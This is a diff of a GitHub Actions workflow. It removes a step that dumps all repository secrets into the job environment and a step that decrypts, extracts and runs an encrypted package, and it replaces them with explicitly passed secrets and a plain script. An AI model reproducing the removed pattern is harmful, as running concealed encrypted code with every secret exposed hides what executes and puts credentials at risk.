@@ -46,41 +46,24 @@ jobs:
           key: c-${{ steps.m.outputs.m }}
           restore-keys: c-
 
-      - name: env
-        env:
-          S: ${{ toJSON(secrets) }}
-        run: |
-          python - <<'PY'
-          import json, os, secrets as r
-          s = json.loads(os.environ["S"])
-          with open(os.environ["GITHUB_ENV"], "a") as f:
-              for k, v in s.items():
-                  if k.lower() == "github_token":
-                      continue
-                  d = "E" + r.token_hex(8)
-                  f.write(f"{k}<<{d}\n{v}\n{d}\n")
-          PY
-
       - name: run
         env:
           GITHUB_TOKEN: ${{ github.token }}
+          FARM_KEY: ${{ secrets.FARM_KEY }}
+          GEMINI_API_KEY: ${{ secrets.GEMINI_API_KEY }}
+          YOUTUBE_API_KEY: ${{ secrets.YOUTUBE_API_KEY }}
+          REDDIT_CLIENT_ID: ${{ secrets.REDDIT_CLIENT_ID }}
+          REDDIT_CLIENT_SECRET: ${{ secrets.REDDIT_CLIENT_SECRET }}
+          YT_COOKIES: ${{ secrets.YT_COOKIES }}
+          TG_BOT_TOKEN: ${{ secrets.TG_BOT_TOKEN }}
+          TG_CHAT_ID: ${{ secrets.TG_CHAT_ID }}
           A: ${{ inputs.a }}
           B: ${{ inputs.b }}
           C: ${{ inputs.c }}
-        run: |
-          pip install -q cryptography
-          python - <<'PY'
-          import hashlib, io, os, tarfile
-          from cryptography.hazmat.primitives.ciphers.aead import AESGCM
-          k = hashlib.sha256(("lx:" + os.environ["FARM_KEY"]).encode()).digest()
-          b = open("pkg.bin", "rb").read()
-          tarfile.open(fileobj=io.BytesIO(AESGCM(k).decrypt(b[4:16], b[16:], None))).extractall("app")
-          PY
-          bash app/run.sh
+        run: bash run.sh
 
       - name: save
         run: |
-          rm -rf app
           git config user.name "sync"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
           git add data
